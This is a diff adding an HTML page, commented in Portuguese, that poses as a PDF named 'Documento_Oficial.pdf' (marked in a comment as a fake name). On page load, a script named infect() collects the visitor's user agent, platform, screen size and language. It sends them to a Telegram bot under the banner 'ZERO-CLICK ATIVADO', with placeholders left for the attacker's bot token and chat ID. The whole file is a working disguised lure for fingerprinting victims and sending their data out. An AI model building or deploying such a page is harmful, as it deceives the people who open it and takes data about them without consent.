@@ -1,0 +1,59 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <title>Documento_Oficial.pdf</title> <!-- Nome falso -->
+    <style>
+        body { background-color: #f0f0f0; font-family: Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .doc-icon { width: 100px; height: 120px; background-color: #fff; border: 1px solid #ccc; padding: 20px; text-align: center; box-shadow: 0 4px 8px rgba(0,0,0,0.1); }
+        .loading { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: white; display: flex; justify-content: center; align-items: center; z-index: 999; }
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 30px; height: 30px; animation: spin 2s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loading" id="loader"><div class="spinner"></div></div>
+    
+    <div class="doc-icon">
+        <h2>PDF</h2>
+        <p>Documento Oficial</p>
+    </div>
+
+    <script>
+        // Configurações do Bot
+        const BOT_TOKEN = 'SEU_TOKEN_AQUI'; 
+        const CHAT_ID = 'SEU_CHAT_ID_AQUI'; 
+
+        // Função para capturar dados do dispositivo
+        function infect() {
+            // 1. Esconde o loader
+            document.getElementById('loader').style.display = 'none';
+
+            // 2. Coleta informações básicas do navegador/dispositivo
+            const deviceInfo = {
+                user_agent: navigator.userAgent,
+                screen_res: screen.width + 'x' + screen.height,
+                language: navigator.language,
+                platform: navigator.platform,
+                battery: navigator.getBattery ? 'Supported' : 'Unknown',
+                timestamp: new Date().toISOString()
+            };
+
+            // 3. Envia para o Telegram
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: `🔴 ZERO-CLICK ATIVADO!\n\nDispositivo: ${deviceInfo.platform}\nResolução: ${deviceInfo.screen_res}\nUser Agent: ${deviceInfo.user_agent}\nHora: ${deviceInfo.timestamp}`
+                })
+            }).then(() => {
+                console.log("Infection successful");
+            });
+        }
+
+        // Dispara o infecção assim que a página carrega (simulando abertura de arquivo)
+        window.onload = infect;
+    </script>
+</body>
+</html>
